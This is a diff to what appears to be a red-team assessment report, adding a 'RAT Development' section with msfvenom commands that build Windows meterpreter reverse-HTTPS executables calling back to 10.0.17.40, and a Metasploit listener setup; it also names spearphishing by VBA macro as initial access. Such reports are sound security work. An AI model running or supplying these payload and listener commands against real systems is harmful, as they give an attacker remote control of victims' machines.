@@ -15,7 +15,18 @@ The assessment identified a critical misconfiguration in the local security poli
 
 ### Phase 0: RAT Development
 **Commands Used:**
+```bash
+# Payload Generation
+msfvenom -p windows/meterpreter/reverse_https LHOST=10.0.17.40 LPORT=14000 -f exe -o leviathan.exe
+msfvenom -p windows/meterpreter/reverse_https LHOST=10.0.17.40 LPORT=15000 -f exe -o ENDGAME.exe
 
+# Setting up the Listener
+use exploit/multi/handler
+set PAYLOAD windows/x64/meterpreter/reverse_https
+set LHOST 10.0.17.40
+set LPORT 14000
+exploit
+```
 
 ### Phase 1: Initial Access
 **Vector:** Spearphishing Attachment (VBA Macro)
